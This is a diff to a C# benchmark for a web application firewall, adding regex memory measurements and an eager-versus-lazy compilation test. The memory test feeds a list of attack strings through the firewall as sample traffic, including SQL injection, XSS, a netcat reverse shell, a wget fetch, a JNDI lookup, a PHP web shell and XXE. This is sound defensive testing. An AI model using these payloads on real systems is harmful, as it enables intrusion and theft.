@@ -100,22 +100,45 @@ if (scenarios.Contains("alloc"))
 
 if (scenarios.Contains("regexes"))
 {
-    // Construction time of each CRS @rx pattern, serially, slowest first.
+    // Construction time and memory of each CRS @rx pattern, serially, costliest first.
     var waf = Engine(WafProfile.Paranoid, RuleEngineMode.On, warmUp: false);
-    var patterns = waf.Rules.SelectMany(r => { var l = new List<string>(); for (var x = r; x is not null; x = x.Chain) { if (x.Operator is Pondhawk.Waf.Operators.RxOperator) { l.Add(x.OperatorData); } } return l; }).Distinct().ToList();
-    var times = new List<(double Ms, string Pattern)>();
+    var ids = new Dictionary<string, SortedSet<int>>();
+    var level = new Dictionary<string, int>();
+    foreach (var rule in waf.Rules)
+    {
+        var pl = rule.Tags.Select(t => t.StartsWith("paranoia-level/", StringComparison.Ordinal) ? int.Parse(t[15..], CultureInfo.InvariantCulture) : 1).DefaultIfEmpty(1).Max();
+        for (var x = rule; x is not null; x = x.Chain)
+        {
+            if (x.Operator is Pondhawk.Waf.Operators.RxOperator)
+            {
+                (ids.TryGetValue(x.OperatorData, out var set) ? set : ids[x.OperatorData] = []).Add(rule.Id);
+                level[x.OperatorData] = Math.Min(level.GetValueOrDefault(x.OperatorData, 9), pl);
+            }
+        }
+    }
+
+    var patterns = ids.Keys.ToList();
+    var costs = new List<(double Ms, long Bytes, string Pattern)>();
+    var kept = new List<object>();
     var total = Stopwatch.StartNew();
     foreach (var p in patterns)
     {
+        var before = GC.GetTotalMemory(forceFullCollection: true);
         var sw = Stopwatch.StartNew();
-        new Pondhawk.Waf.Operators.RegexCache().Get(p);
-        times.Add((sw.Elapsed.TotalMilliseconds, p));
+        kept.Add(new Pondhawk.Waf.Operators.RegexCache().Get(p));
+        var ms = sw.Elapsed.TotalMilliseconds;
+        costs.Add((ms, GC.GetTotalMemory(forceFullCollection: true) - before, p));
     }
 
-    Console.WriteLine($"{patterns.Count} patterns, serial {total.ElapsedMilliseconds} ms");
-    foreach (var (ms, p) in times.OrderByDescending(t => t.Ms).Take(12))
+    Console.WriteLine($"{patterns.Count} patterns, serial {total.ElapsedMilliseconds} ms, {Size(costs.Sum(c => c.Bytes))}");
+    foreach (var g in costs.GroupBy(c => level[c.Pattern]).OrderBy(g => g.Key))
     {
-        Console.WriteLine($"{ms,8:F0} ms  {p.Length,6} chars  {(p.Length > 70 ? p[..70] : p)}");
+        Console.WriteLine($"  paranoia level {g.Key}: {g.Count(),3} patterns, {Size(g.Sum(c => c.Bytes))}");
+    }
+
+    foreach (var (ms, bytes, p) in costs.OrderByDescending(t => t.Bytes).Take(20))
+    {
+        Console.WriteLine($"{Size(bytes),10} {ms,7:F0} ms  {p.Length,6} chars  PL{level[p]}  {string.Join(",", ids[p])}");
     }
 
     var validate = Stopwatch.StartNew();
@@ -186,6 +209,78 @@ if (Run("startup"))
         Request(waf, formBody, html);
         Report($"startup #{i + 1}", $"usable {load,6:F0} ms (cpu {loadCpu,5:F0})   compiled {compiled,6:F0} ms   warm-up {warm,6:F0} ms   first request {sw.Elapsed.TotalMilliseconds,6:F1} ms   rules {waf.Rules.Count}");
     }
+}
+
+if (scenarios.Contains("memory"))
+{
+    // Memory of one Balanced engine, NonBacktracking. Run each mode in its own process: regexes are shared in a process.
+    //   memory eager   every regex built at load (the default)
+    //   memory lazy    each regex built on first use (WafBuilder.CompileRegexesAtLoad = false)
+    //   memory ... norce   also remove the remote command execution rules (RemoveRulesByTag("attack-rce"))
+    var lazy = scenarios.Contains("lazy");
+    var memoryOptions = new WafOptions
+    {
+        Profile = WafProfile.Balanced,
+        RuleEngine = RuleEngineMode.DetectionOnly,
+        WarmUp = false,
+        Configure = b => b.CompileRegexesAtLoad = !lazy,
+    };
+    if (scenarios.Contains("norce"))
+    {
+        memoryOptions.RemoveRulesByTag("attack-rce");
+    }
+
+    var waf = WafServiceCollectionExtensions.CreateEngine(memoryOptions, NullLoggerFactory.Instance);
+    waf.Compiled.Wait();
+    ReportMemory(waf, lazy ? "lazy: loaded" : "eager: loaded");
+    waf.WarmUp();
+    ReportMemory(waf, "  after WarmUp");
+
+    for (var i = 0; i < 2000; i++)
+    {
+        Inspect(waf, "/catalog/items?page=2&sort=price&q=garden+hose", null, null);
+        Inspect(waf, "/api/login?next=%2Fhome&lang=en", "application/x-www-form-urlencoded", formBody);
+        Inspect(waf, "/api/orders", "application/json", Encoding.UTF8.GetBytes("{\"items\":[{\"sku\":\"A-100\",\"qty\":2}],\"note\":\"Leave at the door, please.\"}"));
+    }
+
+    ReportMemory(waf, "  after 6000 normal requests");
+
+    string[] attacks =
+    [
+        "1' OR '1'='1", "1 UNION SELECT username, password FROM users--", "1; DROP TABLE users", "admin'--",
+        "<script>alert(1)</script>", "<img src=x onerror=alert(1)>", "javascript:alert(document.cookie)",
+        "; cat /etc/passwd", "$(id)", "| nc -e /bin/sh 10.0.0.1 4444", "`wget http://x/s.sh`",
+        "../../../../etc/passwd", "....//....//etc/shadow", "php://filter/convert.base64-encode/resource=index.php",
+        "<?php system($_GET['c']); ?>", "${jndi:ldap://x/a}", "{{7*7}}", "require('child_process').exec('id')",
+        "<!ENTITY xxe SYSTEM \"file:///etc/passwd\">", "http://169.254.169.254/latest/meta-data/",
+        "%27%20OR%201%3D1--", "<svg/onload=alert`1`>", "AND SLEEP(5)", "() { :; }; /bin/bash -c id",
+    ];
+    foreach (var a in attacks)
+    {
+        var q = Uri.EscapeDataString(a);
+        Inspect(waf, "/search?q=" + q, null, null);
+        Inspect(waf, "/" + q, null, null);
+        Inspect(waf, "/api/x", "application/x-www-form-urlencoded", Encoding.UTF8.GetBytes("a=" + q));
+        Inspect(waf, "/api/x", "application/json", Encoding.UTF8.GetBytes("{\"a\":\"" + a.Replace("\\", "\\\\").Replace("\"", "\\\"") + "\"}"));
+        Inspect(waf, "/", null, null, ("User-Agent", a));
+        Inspect(waf, "/", null, null, ("Cookie", "s=" + q));
+    }
+
+    ReportMemory(waf, $"  after {attacks.Length * 6} attack requests");
+
+    // The most traffic can build: every regex of a rule at paranoia level 2 or lower (Balanced runs no higher).
+    foreach (var rule in waf.Rules.Where(r => !r.Tags.Any(t => t is "paranoia-level/3" or "paranoia-level/4")))
+    {
+        for (var r = rule; r is not null; r = r.Chain)
+        {
+            if (r.Operator is Pondhawk.Waf.Operators.RxOperator rx)
+            {
+                _ = rx.Regex;
+            }
+        }
+    }
+
+    ReportMemory(waf, "  every regex at paranoia level 1-2");
 }
 
 if (Run("request"))
@@ -372,6 +467,63 @@ static async Task MeasureAsync(string name, int warmup, int n, Func<Task> action
 static string Time(TimeSpan t) => t.TotalMilliseconds >= 10 ? $"{t.TotalMilliseconds:F0} ms" : $"{t.TotalMicroseconds:F0} us";
 
 static string Size(long b) => b >= 1 << 20 ? $"{b / 1048576.0:F1} MiB" : $"{b / 1024.0:F1} KiB";
+
+static void Inspect(WafEngine waf, string target, string? contentType, byte[]? body, params (string Name, string Value)[] headers)
+{
+    using var tx = waf.NewTransaction();
+    tx.ProcessConnection("10.0.0.1", 5555, "10.0.0.2", 443);
+    tx.ProcessUri(target, body is null ? "GET" : "POST", "HTTP/1.1");
+    tx.AddRequestHeader("Host", "app.example.com");
+    tx.AddRequestHeader("Accept", "*/*");
+    var agent = false;
+    foreach (var (name, value) in headers)
+    {
+        tx.AddRequestHeader(name, value);
+        agent |= name == "User-Agent";
+    }
+
+    if (!agent)
+    {
+        tx.AddRequestHeader("User-Agent", "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/120 Safari/537.36");
+    }
+
+    if (body is not null)
+    {
+        tx.AddRequestHeader("Content-Type", contentType!);
+        tx.AddRequestHeader("Content-Length", body.Length.ToString(CultureInfo.InvariantCulture));
+    }
+
+    tx.ProcessRequestHeaders();
+    if (body is not null)
+    {
+        tx.WriteRequestBody(body);
+    }
+
+    tx.ProcessRequestBody();
+    tx.ProcessLogging();
+}
+
+static void ReportMemory(WafEngine waf, string name)
+{
+    var regexes = new HashSet<Lazy<System.Text.RegularExpressions.Regex>>(ReferenceEqualityComparer.Instance);
+    foreach (var rule in waf.Rules)
+    {
+        for (var r = rule; r is not null; r = r.Chain)
+        {
+            if (r.Operator is Pondhawk.Waf.Operators.RxOperator rx)
+            {
+                regexes.Add(rx.DeferredRegex);
+            }
+        }
+    }
+
+    GC.Collect(2, GCCollectionMode.Forced, blocking: true, compacting: true);
+    GC.WaitForPendingFinalizers();
+    GC.Collect(2, GCCollectionMode.Forced, blocking: true, compacting: true);
+    var managed = GC.GetTotalMemory(forceFullCollection: true);
+    var rss = Process.GetCurrentProcess().WorkingSet64;
+    Report(name, $"managed {Size(managed),10}   rss {Size(rss),10}   regexes built {regexes.Count(l => l.IsValueCreated)}/{regexes.Count}");
+}
 
 static void Report(string name, string value) => Console.WriteLine($"{name,-36} {value}");
 
